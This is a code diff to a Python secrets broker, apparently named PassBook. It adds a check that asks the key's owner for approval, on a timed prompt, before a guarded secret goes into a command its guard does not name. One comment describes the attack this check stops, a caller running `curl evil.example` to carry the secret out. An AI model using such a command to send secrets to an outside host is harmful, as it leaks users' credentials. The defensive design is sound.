@@ -61,7 +61,7 @@ import threading
 import time
 import urllib.parse
 from pathlib import Path
-from typing import Any, Iterable, Mapping, Sequence
+from typing import Any, Callable, Iterable, Mapping, Sequence
 
 import passbook
 import passbook_access as access
@@ -428,28 +428,33 @@ def _sweep_late(now: float) -> None:
 
 
 def _open_request(app: str, agent: str, keys: list[str], workspace: str, project: str,
-                  kind: str = "read", host: str = "") -> dict[str, Any] | None:
-    """A request to use exactly these keys (or, for `send`, to send them to this host), from the same asker,
-    not yet answered. Called with the lock held."""
+                  kind: str = "read", host: str = "", command: str = "") -> dict[str, Any] | None:
+    """A request to use exactly these keys (or, for `send`, to send them to this host; for `run`, to put them
+    into this command), from the same asker, not yet answered. Called with the lock held."""
     wanted = sorted(keys)
     for item in _PENDING.values():
         if (item["kind"] == kind and not item["decision"] and item["app"] == app
                 and (item.get("agent") or "") == (agent or "") and item["workspace"] == workspace
                 and (item.get("project") or "") == (project or "") and item["keys"] == wanted
-                and (item.get("host") or "") == (host or "")):
+                and (item.get("host") or "") == (host or "")
+                and (item.get("command") or "") == (command or "")):
             return item
     return None
 
 
-def _spend_late_pass(app: str, agent: str, keys: Iterable[str], workspace: str, project: str) -> str:
-    """Spend a pass left by a late Allow that covers these keys. Returns who allowed it, or ""."""
+def _spend_late_pass(app: str, agent: str, keys: Iterable[str], workspace: str, project: str,
+                     command: str = "") -> str:
+    """Spend a pass left by a late Allow that covers these keys. Returns who allowed it, or "".
+
+    A pass from a guarded key's command question (`command`) is spent only on that command's guard check."""
     wanted = set(keys)
     now = time.time()
     with _PENDING_LOCK:
         _sweep_late(now)
         for held in _LATE_PASSES:
             if (held["app"] == app and held["agent"] == (agent or "") and held["workspace"] == workspace
-                    and held["project"] == (project or "") and wanted <= set(held["keys"])):
+                    and held["project"] == (project or "") and wanted <= set(held["keys"])
+                    and (held.get("command") or "") == (command or "")):
                 _LATE_PASSES.remove(held)
                 return held["approved_by"] or "owner"
     return ""
@@ -481,9 +486,13 @@ def _settle_covered(grant: Mapping[str, Any] | None, *, root: Path | None, only:
     settled = {"granted": 0, "narrowed": 0, "cleared": 0}
     home = str(store_root(root))
     with _PENDING_LOCK:
+        # A guarded key's command question is about the command, so only a grant that names that command
+        # answers it: a grant to use the key elsewhere is not a yes to this command.
         open_now = [dict(item) for item in _PENDING.values()
                     if item.get("kind") == "read" and not item.get("decision") and item.get("_root") == home
-                    and (not only or item["id"] == only)]
+                    and (not only or item["id"] == only)
+                    and (not item.get("command")
+                         or (grant and item["command"] in (grant.get("commands") or [])))]
     if not open_now:
         return settled
     grant = grant or {}
@@ -627,13 +636,13 @@ def _queue(app: str, keys: list[str], reason: str,
            caller: Mapping[str, Any] | None = None, agent: str = "",
            account: str = "", face: Mapping[str, str] | None = None,
            host: str = "", matches: Mapping[str, str] | None = None,
-           once_only: bool = False) -> tuple[str, threading.Event]:
+           once_only: bool = False, command: str = "") -> tuple[str, threading.Event]:
     party = _party_of(caller)
     where = _where_of(caller)
     workspace = workspace or _here(root)
     with _PENDING_LOCK:
         _sweep_late(time.time())
-        same = (_open_request(app, agent, keys, workspace, project, kind, host)
+        same = (_open_request(app, agent, keys, workspace, project, kind, host, command)
                 if kind in ("read", "send") else None)
         if same is not None:
             # The same agent asking again for the same keys: one request, not a second card.
@@ -698,6 +707,8 @@ def _queue(app: str, keys: list[str], reason: str,
             # host's name carries too ("" where none does, which the card shows as a warning).
             **({"host": host, "matches": {key: str((matches or {}).get(key) or "") for key in sorted(keys)}}
                if kind == "send" else {}),
+            # A guarded key's question: the command it would go into, which its guard does not name.
+            **({"command": command} if command else {}),
         }
         if party:
             _ASKERS[party] = time.time()
@@ -1059,6 +1070,7 @@ def resolve(request_id: str, *, approve: bool, remember: str = "", approved_by: 
                 _LATE_PASSES.append({"app": item["app"], "agent": item.get("agent") or "",
                                      "keys": list(item["keys"]), "workspace": item["workspace"],
                                      "project": item.get("project") or "", "approved_by": approved_by,
+                                     "command": item.get("command") or "",
                                      "expires": time.time() + LATE_SECONDS})
     if approve and item["kind"] == "send":
         # Saved before the waiting request is woken, so the proxy it is holding finds the host allowed.
@@ -1074,10 +1086,12 @@ def resolve(request_id: str, *, approve: bool, remember: str = "", approved_by: 
         unlock = access.open_session(
             duration=remember, keys=item["keys"], app=item["app"], agent=item.get("agent") or "",
             reason=f"approved: {item['reason']}"[:200], approved_by=approved_by,
-            workspace=item["workspace"], root=Path(item["_root"]))
+            workspace=item["workspace"], root=Path(item["_root"]),
+            commands=[item["command"]] if item.get("command") else ())
         _record("unlock", item["keys"], app=item["app"], granted=True,
-                reason=f"{item.get('asker') or item['app']} may use these {access.describe_grant(unlock['duration_seconds'])} "
-                       f"(answered by {approved_by})"[:200],
+                reason=f"{item.get('asker') or item['app']} may use these "
+                       + (f"in `{str(item['command'])[:80]}` " if item.get("command") else "")
+                       + f"{access.describe_grant(unlock['duration_seconds'])} (answered by {approved_by})"[:200],
                 workspace=item["workspace"], root=Path(item["_root"]))
         settled = _settle_covered(unlock, root=Path(item["_root"]))
     event.set()
@@ -1115,6 +1129,70 @@ def _send_allowed(item: Mapping[str, Any], approved_by: str) -> bool:
             reason=f"may be sent to {host} from now on (answered by {approved_by})"[:200],
             workspace=item["workspace"], root=root)
     return True
+
+
+def _guard_commands(allowed: list[str], refused: list, command: Sequence[str], policy: Mapping[str, Any], *,
+                    app: str, reason: str, workspace: str, project: str, root: Path | None,
+                    payload: Mapping[str, Any], caller: Mapping[str, Any] | None,
+                    waiting: Callable[[list[str]], Any] | None = None) -> list[str]:
+    """The second bound on a run: a guarded key goes only into a command its owner has allowed.
+
+    Allowed means its guard names the command, or the owner said yes to the key in this exact command
+    for a span that is still open. Otherwise the owner is asked, on PassBook's own key card: the same
+    card as any key, with Allow once, an hour, a day, and the longer spans behind Touch ID or a passkey,
+    and the command written on it. Liam, 2026-12-11, after a guarded Cloudflare key was withheld from a
+    script with nobody asked: "u cant just prompt my passbook asking me to approve like all the other
+    keys", then "make it use the exact same passbook prompt UI that lets me select the amount of time".
+    The span answers this key in this command: `access.open_session(commands=...)`. Asked only when
+    nothing else was refused, so a yes is never spent on a run that goes ahead without the rest of what
+    it asked for. Never asked in a chat, as no guarded key is. Returns the keys that may go in; the rest
+    are added to `refused` with the reason.
+    """
+    import passbook_grant
+    agent = _agent_of(payload)
+    keeping, unbound, line, said = [], [], "", {}
+    for key in allowed:
+        verdict = passbook_grant.command_allowed(key, command, policy)
+        if verdict["allowed"]:
+            keeping.append(key)
+        elif verdict.get("askable"):
+            line = str(verdict.get("line") or "")
+            if access.command_session_covers(app, key, line, root=root, workspace=workspace, agent=agent):
+                keeping.append(key)
+            else:
+                unbound.append(key)
+                said[key] = verdict["why"]
+        else:
+            refused.append((key, verdict["why"]))
+    if not unbound:
+        return keeping
+    if refused:
+        refused.extend((key, said[key]) for key in unbound)
+        return keeping
+    passed = _spend_late_pass(app, agent, unbound, workspace, project, command=line)
+    if passed:
+        _record("use", unbound, app=app, granted=True,
+                reason=f"into `{line[:100]}`, allowed after it stopped waiting (answered by {passed})"[:200],
+                workspace=workspace, root=root)
+        return keeping + unbound
+    request_id, event = _queue(app, unbound, reason, kind="read", workspace=workspace, project=project,
+                               root=root, caller=caller, agent=agent,
+                               account=_account_of(payload), face=_face_of(payload), command=line)
+    _record("ask", unbound, app=app, granted=False, reason=f"to run `{line[:100]}`: {reason}"[:200],
+            workspace=workspace, root=root)
+    if waiting is not None:
+        try:
+            waiting(unbound)
+        except Exception:  # noqa: BLE001 - saying so is a courtesy; the question is still open
+            pass
+    decision = _await_decision(request_id, event)
+    if decision == "approve":
+        keeping.extend(unbound)
+    else:
+        waited = (f"no answer in time; it stays open in PassBook for {LATE_SECONDS // 60} minutes, "
+                  f"and once allowed the next try goes through")
+        refused.extend((key, "declined" if decision == "deny" else waited) for key in unbound)
+    return keeping
 
 
 def _await_decision(request_id: str, event: threading.Event) -> str:
@@ -3245,12 +3323,8 @@ def _spawn(payload: Mapping[str, Any], root: Path | None,
     # goes into the commands its owner named and no others. Without this, spawn
     # would be a prettier `get` — the caller picks `curl evil.example` and the
     # value leaves by the front door while our redaction scrubs an empty stdout.
-    keeping = []
-    for key in allowed:
-        verdict = passbook_grant.command_allowed(key, command, policy)
-        (keeping if verdict["allowed"] else refused).append(
-            key if verdict["allowed"] else (key, verdict["why"]))
-    allowed = keeping
+    allowed = _guard_commands(allowed, refused, command, policy, app=app, reason=reason, workspace=workspace,
+                              project=project, root=root, payload=payload, caller=caller)
 
     values = _resolve_values(allowed, workspace=workspace, root=root, app=app)
     missing = [key for key in allowed if key not in values]
@@ -3679,12 +3753,12 @@ def _spawn_streaming(payload: Mapping[str, Any], root: Path | None,
         waiting=lambda keys: send({"t": "err", "d": (
             f"PassBook: waiting for the owner to allow {', '.join(keys)}. "
             "They answer in PassBook or on their phone.\n")}))
-    keeping = []
-    for key in allowed:
-        verdict = passbook_grant.command_allowed(key, command, policy)
-        (keeping if verdict["allowed"] else refused).append(
-            key if verdict["allowed"] else (key, verdict["why"]))
-    allowed = keeping
+    allowed = _guard_commands(
+        allowed, refused, command, policy, app=app, reason=reason, workspace=workspace, project=project,
+        root=root, payload=payload, caller=caller,
+        waiting=lambda keys: send({"t": "err", "d": (
+            f"PassBook: waiting for the owner to allow {', '.join(keys)} into this command. "
+            "They answer in PassBook or on their phone.\n")}))
 
     if allowed:
         _refresh_if_needed(allowed, root, workspace=workspace)
